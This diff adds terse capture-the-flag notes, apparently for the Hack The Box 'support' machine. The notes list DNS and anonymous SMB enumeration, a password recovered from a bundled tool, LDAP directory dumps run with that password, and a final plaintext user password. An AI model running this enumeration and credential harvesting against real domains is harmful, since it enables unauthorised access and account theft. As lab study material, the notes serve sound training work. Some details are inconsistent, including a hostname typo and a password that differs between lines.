@@ -1,0 +1,18 @@
+$ dig @10.10.11.174 suppot.htb any
+--> dc.support.htb
+
+$ smbclient -N -L \\\\10.10.11.174\support-tools
+SMB:> mask ""
+SMB:> recurse ON
+SMB:> prompt OFF
+SMB:> mget *
+
+$ mono UserInfo.exe -v find -first seawolf
+--> wireshark
+pwd: nvEfEK16^1aM4$e7AclUf8x$tRWxPW01%lmz
+
+$ ldapsearch -x -H ldap://dc.support.htb -D 'SUPPORT\ldap' -w 'nvEfEK16^1aM4$e7AclUf8x$tRWxPWO1%lmz' -b "CN=Users,DC=SUPPORT,DC=HTB" | tee ldap_dc.support.htb.txt
+$ ldapdomaindump -u 'support\ldap' -p 'nvEfEK16^1aM4$e7AclUf8x$tRWxPWO1%lmz' dc.support.htb
+
+user: support
+pass: Ironside47pleasure40Watchful
